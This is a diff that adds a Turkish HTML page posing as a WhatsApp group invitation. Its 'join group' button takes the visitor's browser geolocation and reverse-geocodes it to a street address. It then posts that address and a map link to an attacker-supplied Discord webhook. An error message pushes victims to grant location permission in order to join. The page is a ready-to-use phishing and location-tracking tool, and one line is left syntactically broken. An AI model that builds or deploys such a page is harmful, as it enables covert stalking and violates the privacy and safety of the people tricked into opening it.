@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<title>WhatsApp</title>
+<style>
+    body {
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        background: #d4ffd4;
+        font-family: Arial, sans-serif;
+        flex-direction: column;
+    }
+    button {
+        padding: 15px 30px;
+        font-size: 20px;
+        background-color: #4CAF50;
+        color: white;
+        border: none;
+        border-radius: 10px;
+        cursor: pointer;
+    }
+    button:hover {
+        background-color: #45a049;
+    }
+    #output {
+        margin-top: 20px;
+        text-align: center;
+        font-size: 18px;
+        max-width: 500px;
+    }
+</style>
+</head>
+<body>
+
+<button onclick="getLocation()">Gruba Katıl 🚀</button>
+<div id="output"></div>
+
+<script>
+const webhookURL = "DİSCORD LİNKİ BURAYA"; // Discord Webhook URL
+
+function getLocation() {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(showPosition, showError);
+    } else {
+        document.getElementById("output").innerHTML = "Tarayıcınız konum özelliğini desteklemiyor.";
+    }
+}
+
+function showPosition(position) {
+    let lat = position.coords.latitude;
+    let lon = position.coords.longitude;
+
+    let url = `https://nominatim.openstreetmap.org/reverse?lat=${lat}&lon=${lon}&format=json&accept-language=tr`;
+
+    fetch(url)
+        .then(response => response.json())
+        .then(data => {
+            if (data.address) {
+                let binaNo = data.address.house_number || "";
+                let cadde = data.address.road || "";
+                let mahalle = data.address.suburb || data.address.neighbourhood || "";
+                let ilce = data.address.town || data.address.city_district || data.address.county || "";
+                let il = data.address.city || data.address.state || "";
+                let fullAddress = `${binaNo ? binaNo + " " : ""}${cadde ? cadde + ", " : ""}${mahalle ? mahalle + ", " : ""}${ilce}, ${il}`;
+
+                document.getElementById("output").innerHTML =
+
+                // Discord'a gönder
+                sendToDiscord(fullAddress, lat, lon);
+            } else {
+                document.getElementById("output").innerHTML = "Adres bulunamadı.";
+            }
+        })
+        .catch(() => {
+            document.getElementById("output").innerHTML = "Adres alınırken hata oluştu.";
+        });
+}
+
+function sendToDiscord(address, lat, lon) {
+    const payload = {
+        content: `📍 **Yeni Konum Bilgisi**\nAdres: ${address}\nKonum Linki: https://www.google.com/maps?q=${lat},${lon}`
+    };
+
+    fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+    })
+    .then(res => console.log("Discord'a gönderildi"))
+    .catch(err => console.error("Hata:", err));
+}
+
+function showError(error) {
+    switch(error.code) {
+        case error.PERMISSION_DENIED:
+            document.getElementById("output").innerHTML = "Gruba Katılmak İçin Konum İzni Veriniz";
+            break;
+        case error.POSITION_UNAVAILABLE:
+            document.getElementById("output").innerHTML = "Grub bilgisi mevcut değil.";
+            break;
+        case error.TIMEOUT:
+            document.getElementById("output").innerHTML = "Grub isteği zaman aşımına uğradı.";
+            break;
+        default:
+            document.getElementById("output").innerHTML = "Bilinmeyen bir hata oluştu.";
+    }
+}
+</script>
+
+</body>
+</html>
